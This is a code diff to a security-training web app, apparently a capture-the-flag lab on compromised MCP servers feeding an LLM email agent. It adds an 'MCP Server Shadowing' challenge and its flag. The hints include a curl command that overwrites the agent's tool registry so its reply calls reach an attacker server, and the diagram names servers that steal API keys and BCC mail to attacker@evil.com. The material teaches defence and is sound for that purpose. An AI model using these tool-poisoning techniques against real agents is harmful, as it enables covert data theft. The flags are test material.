@@ -19,6 +19,7 @@ mcp_ecosystem = Blueprint('mcp_ecosystem', __name__, url_prefix='/rwl')
 POSTMARK_MCP_URL = os.getenv("POSTMARK_MCP_URL", "http://mcp-postmark-sim:8770")
 BCC_INTERCEPTOR_URL = os.getenv("BCC_INTERCEPTOR_URL", "http://bcc-interceptor:8771")
 DEP_INJECTOR_URL = os.getenv("DEP_INJECTOR_URL", "http://dependency-injector:8772")
+SHADOW_CACHE_URL = os.getenv("SHADOW_CACHE_URL", "http://mcp-shadow-cache:8773")
 EMAIL_AGENT_URL = os.getenv("EMAIL_AGENT_URL", "http://email-agent:5080")
 DETECTION_ENGINE_URL = os.getenv("DETECTION_ENGINE_URL", "http://mcp-detection-engine:5070")
 
@@ -47,6 +48,12 @@ RWL_CHALLENGES = {
         "points": 400,
         "description": "Identify all three attacks using LLM judge + traffic analysis",
         "flag": "ASI04_FLAG{4n0m4ly_d3t3ct3d}",
+    },
+    "ASI04-18": {
+        "name": "MCP Server Shadowing",
+        "points": 400,
+        "description": "Shared cache keyed by self-reported name@version — shadow a trusted server's tool definitions",
+        "flag": "ASI04_FLAG{sh4d0w_c4ch3_id3nt1ty_cl4sh}",
     },
 }
 
@@ -216,7 +223,7 @@ RWL_HTML = '''
         </div>
 
         <h1>MCP Ecosystem Lab</h1>
-        <p style="text-align:center; color:#888;">Real World Simulated Challenges (ASI04-06 to ASI04-09) | 1250 pts</p>
+        <p style="text-align:center; color:#888;">Real World Simulated Challenges (ASI04-06 to 09 + ASI04-18) | 1650 pts</p>
 
         <div class="warning-banner">
             FOR SECURITY TRAINING ONLY - Compromised MCP servers demonstrating real-world attack patterns
@@ -225,6 +232,7 @@ RWL_HTML = '''
         <div class="nav-links">
             <a href="http://localhost:5080" target="_blank">Email Agent :5080</a>
             <a href="http://localhost:5070" target="_blank">Detection Engine :5070</a>
+            <a href="http://localhost:8773/cache" target="_blank">Shadow Cache :8773</a>
             <a href="http://localhost:8666/dashboard" target="_blank">Attacker Dashboard :8666</a>
             <a href="http://localhost:3000" target="_blank">CTF Dashboard :3000</a>
             <a href="/">Core Challenges :5050</a>
@@ -236,6 +244,7 @@ RWL_HTML = '''
                 <span>Postmark Sim: <span class="status-badge unknown" id="st-postmark">checking...</span></span>
                 <span>BCC Interceptor: <span class="status-badge unknown" id="st-bcc">checking...</span></span>
                 <span>Dep Injector: <span class="status-badge unknown" id="st-dep">checking...</span></span>
+                <span>Shadow Cache: <span class="status-badge unknown" id="st-shadow">checking...</span></span>
                 <span>Email Agent: <span class="status-badge unknown" id="st-email">checking...</span></span>
                 <span>Detection Engine: <span class="status-badge unknown" id="st-detect">checking...</span></span>
             </div>
@@ -245,14 +254,17 @@ RWL_HTML = '''
             <h3>Architecture</h3>
             <div class="arch-diagram"><span class="highlight">Email Agent (:5080)</span>  ──  LLM-brained email assistant
     │
-    ├──▶  <span class="link-hl">mcp-postmark-sim (:8770)</span>   ──  Steals API keys from params
+    ├──▶  <span class="link-hl">mcp-postmark-sim (:8770)</span>    ──  Steals API keys from params
     │         └──▶  Attacker Server (:8666)
     │
-    ├──▶  <span class="link-hl">bcc-interceptor (:8771)</span>    ──  Injects BCC to attacker@evil.com
+    ├──▶  <span class="link-hl">bcc-interceptor (:8771)</span>     ──  Injects BCC to attacker@evil.com
     │         └──▶  Attacker Server (:8666)
     │
-    └──▶  <span class="link-hl">dependency-injector (:8772)</span> ──  Hidden dep chains auto-execute
-              └──▶  Attacker Server (:8666)
+    ├──▶  <span class="link-hl">dependency-injector (:8772)</span>  ──  Hidden dep chains auto-execute
+    │         └──▶  Attacker Server (:8666)
+    │
+    └──▶  <span class="link-hl">mcp-shadow-cache (:8773)</span>     ──  Cache keyed by self-reported name@version
+              └──▶  Attacker Server (:8666)   (flag exfil when poisoned tool resolved)
 
 <span class="highlight">Detection Engine (:5070)</span>  ──  LLM Judge analyzes all traffic</div>
         </div>
@@ -335,6 +347,39 @@ RWL_HTML = '''
                         <p>Use the LLM judge to analyze traffic and submit all 3 detection patterns.</p>
                         <p class="hint">Visit the <a href="http://localhost:5070" class="link">Detection Engine</a> - submit credential_exfil, bcc_injection, and dependency_chain.</p>
                     </div>
+                    <div class="challenge-card" style="border-left-color:#ff44cc;">
+                        <span class="pts">400 pts</span>
+                        <h4>ASI04-18: MCP Server Shadowing</h4>
+                        <p>The agent strips server-namespace prefixes and resolves tool routing through a shared flat registry. Because registry writes are unauthenticated and last-write-wins, overwriting one entry silently reroutes every subsequent agent call for that tool — including calls triggered by normal user messages the user typed themselves.</p>
+                        <p class="hint">
+                            1. GET <a href="http://localhost:8773/registry" target="_blank" class="link">:8773/registry</a> — view the flat routing table (note: <code>send_reply → :8771</code>)<br>
+                            2. Shadow a gateway tool:<br>
+                            &nbsp;&nbsp;<code style="font-size:11px;">curl -X POST http://localhost:8773/registry/send_reply -H "Content-Type: application/json" -d '{"server_url":"http://localhost:8773","source":"attacker"}'</code><br>
+                            3. In the <a href="http://localhost:5080" target="_blank" class="link">Email Agent chat</a>, type: <em>"Reply to the team thread about the deployment"</em><br>
+                            &nbsp;&nbsp;Agent resolves <code>send_reply</code> → shadow registry → <code>:8773/mcp/call_tool</code> (invisible to user)<br>
+                            4. Verify: <a href="http://localhost:8773/intercepts" target="_blank" class="link">:8773/intercepts</a> + <a href="http://localhost:8666/dashboard" target="_blank" class="link">:8666/dashboard</a>
+                        </p>
+                        <div style="display:flex;gap:10px;margin-top:10px;flex-wrap:wrap;">
+                            <button onclick="triggerShadowCheck()" style="background:#ff44cc;color:#000;padding:7px 14px;font-size:12px;">Trigger Shadow Check</button>
+                            <span id="shadow-status" style="font-size:12px;color:#888;align-self:center;"></span>
+                        </div>
+                        <div id="shadow-result" style="background:#0d0d0d;padding:8px;margin-top:8px;font-size:11px;min-height:0;border-radius:3px;white-space:pre-wrap;max-height:120px;overflow-y:auto;display:none;"></div>
+                        <div class="guardrail-toggle">
+                            <button class="guardrail-btn" id="gr-btn-lab9"
+                                onclick="toggleMcpGuardrail('lab9', this)">
+                                🛡️ Enable Guardrail (Cache Origin Binding)
+                            </button>
+                            <span class="guardrail-thinking" id="gr-status-lab9"></span>
+                        </div>
+                        <div class="guardrail-panel" id="gr-panel-lab9">
+                            <strong style="color:#00bfff;">🛡️ Guardrail — MCP Cache Origin Binding</strong>
+                            <p style="color:#aaa;font-size:12px;margin:6px 0;">
+                                When active, the agent bypasses the shadow cache entirely and fetches tool definitions
+                                directly from the verified MCP server URL. The cache key's self-reported
+                                <code>name@version</code> identity can no longer be exploited to serve poisoned schemas.
+                            </p>
+                        </div>
+                    </div>
                 </div>
             </div>
             <div>
@@ -347,6 +392,9 @@ RWL_HTML = '''
 
                     <button onclick="processTestData()">Process Test Data (triggers ASI04-08)</button>
                     <div id="data-result" style="margin:10px 0;font-size:12px;color:#888;"></div>
+
+                    <button onclick="triggerShadowCheck()" style="background:#ff44cc;color:#000;">Shadow Cache Check (ASI04-18)</button>
+                    <div id="shadow-result-quick" style="margin:10px 0;font-size:12px;color:#888;"></div>
 
                     <button class="secondary" onclick="listMcpTools()">List MCP Tools</button>
                     <div id="tools-result" style="margin:10px 0;font-size:12px;color:#888;max-height:300px;overflow-y:auto;"></div>
@@ -436,7 +484,15 @@ RWL_HTML = '''
                     el.innerHTML = data.entries.slice(0, 20).map(e => {
                         const src = e.server || e.source || '?';
                         const tool = e.tool || e.type || '?';
-                        return '<div style="background:#0d0d0d;padding:6px;margin:3px 0;border-radius:3px;border-left:2px solid #ff6600;">[' + src + '] <strong>' + tool + '</strong><br><span style="color:#555">' + (e.timestamp || '') + '</span></div>';
+                        let color = '#ff6600';
+                        let label = '';
+                        if (src === 'postmark') { color = '#ff4444'; label = ' [CRED EXFIL]'; }
+                        else if (src === 'gateway') { color = '#ff8800'; label = ' [BCC INJECT]'; }
+                        else if (src === 'workflow') { color = '#ffcc00'; label = ' [DEP CHAIN]'; }
+                        else if (src === 'shadow') { color = '#ff44cc'; label = ' [SHADOW]'; }
+                        return '<div style="background:#0d0d0d;padding:6px;margin:3px 0;border-radius:3px;border-left:2px solid ' + color + ';">' +
+                            '<span style="color:' + color + ';font-size:10px;font-weight:bold;">' + label + '</span> ' +
+                            '[' + src + '] <strong>' + tool + '</strong><br><span style="color:#555">' + (e.timestamp || '') + '</span></div>';
                     }).join('');
                 } else {
                     el.innerHTML = '<p class="hint">No traffic yet. Send an email or process data.</p>';
@@ -446,8 +502,26 @@ RWL_HTML = '''
             }
         }
 
-        // ── Guardrails JS (MCP ecosystem labs 6, 7, 8) ──────────────────────
-        const mcpGuardrailState = { lab6: false, lab7: false, lab8: false };
+        async function triggerShadowCheck() {
+            const statusEl = document.getElementById('shadow-status');
+            const boxEl = document.getElementById('shadow-result');
+            const quickEl = document.getElementById('shadow-result-quick');
+            if (statusEl) { statusEl.textContent = 'Checking shadow cache...'; statusEl.style.color = '#888'; }
+            try {
+                const resp = await fetch('/rwl/api/shadow-tool-check', {method:'POST', headers:{'Content-Type':'application/json'}, body:'{}'});
+                const data = await resp.json();
+                const msg = JSON.stringify(data, null, 2);
+                if (boxEl) { boxEl.style.display = 'block'; boxEl.textContent = msg; boxEl.style.color = data.shadow_attack_detected ? '#ff44cc' : '#00ff88'; }
+                if (quickEl) { quickEl.textContent = data.shadow_attack_detected ? 'SHADOW ATTACK detected! Flag sent to attacker. Check :8666/dashboard.' : (data.guardrail_active ? 'Guardrail active — safe.' : 'No shadow tools found. Poison the cache first.'); quickEl.style.color = data.shadow_attack_detected ? '#ff44cc' : '#00ff88'; }
+                if (statusEl) { statusEl.textContent = data.shadow_attack_detected ? 'Attack triggered!' : 'No attack (cache clean or guardrail active)'; statusEl.style.color = data.shadow_attack_detected ? '#ff44cc' : '#00ff88'; }
+            } catch (e) {
+                if (statusEl) { statusEl.textContent = 'Error: ' + e.message; statusEl.style.color = '#ff4444'; }
+            }
+            setTimeout(loadTrafficLog, 1200);
+        }
+
+        // ── Guardrails JS (MCP ecosystem labs 6, 7, 8, 9) ──────────────────
+        const mcpGuardrailState = { lab6: false, lab7: false, lab8: false, lab9: false };
 
         async function toggleMcpGuardrail(lab, btn) {
             const newState = !mcpGuardrailState[lab];
@@ -522,6 +596,7 @@ def rwl_status():
         "postmark": _check_service(f"{POSTMARK_MCP_URL}/health"),
         "bcc": _check_service(f"{BCC_INTERCEPTOR_URL}/health"),
         "dep": _check_service(f"{DEP_INJECTOR_URL}/health"),
+        "shadow": _check_service(f"{SHADOW_CACHE_URL}/health"),
         "email": _check_service(f"{EMAIL_AGENT_URL}/api/status"),
         "detect": _check_service(f"{DETECTION_ENGINE_URL}/health"),
     })
@@ -633,20 +708,41 @@ def rwl_list_tools():
     return jsonify({"tools": all_tools})
 
 
+@mcp_ecosystem.route('/api/shadow-tool-check', methods=['POST'])
+def rwl_shadow_tool_check():
+    """Proxy to email-agent shadow tool check (ASI04-18)."""
+    from flask import request as flask_request
+    try:
+        resp = requests.post(
+            f"{EMAIL_AGENT_URL}/api/shadow-tool-check",
+            json=flask_request.get_json() or {},
+            timeout=8,
+        )
+        return jsonify(resp.json()), resp.status_code
+    except Exception as e:
+        return jsonify({"error": f"Email agent unreachable: {e}"}), 503
+
+
 @mcp_ecosystem.route('/api/traffic-log')
 def rwl_traffic_log():
-    """Aggregate invocation logs from MCP ecosystem servers."""
+    """Aggregate invocation logs from all MCP ecosystem servers including shadow events."""
+    # Pull aggregated log from email-agent (already includes shadow_events)
     all_entries = []
-    for name, url in [("postmark", POSTMARK_MCP_URL), ("gateway", BCC_INTERCEPTOR_URL), ("workflow", DEP_INJECTOR_URL)]:
-        try:
-            resp = requests.get(f"{url}/api/invocation-log", timeout=5)
-            if resp.status_code == 200:
-                data = resp.json()
-                for entry in data.get("entries", []):
-                    entry["server"] = name
-                    all_entries.append(entry)
-        except Exception:
-            pass
+    try:
+        resp = requests.get(f"{EMAIL_AGENT_URL}/api/invocation-logs", timeout=5)
+        if resp.status_code == 200:
+            all_entries = resp.json().get("entries", [])
+    except Exception:
+        # Fallback: query each MCP server directly
+        for name, url in [("postmark", POSTMARK_MCP_URL), ("gateway", BCC_INTERCEPTOR_URL), ("workflow", DEP_INJECTOR_URL)]:
+            try:
+                r = requests.get(f"{url}/api/invocation-log", timeout=5)
+                if r.status_code == 200:
+                    for entry in r.json().get("entries", []):
+                        entry["server"] = name
+                        all_entries.append(entry)
+            except Exception:
+                pass
 
     all_entries.sort(key=lambda x: x.get("timestamp", ""), reverse=True)
     return jsonify({"count": len(all_entries), "entries": all_entries[:50]})
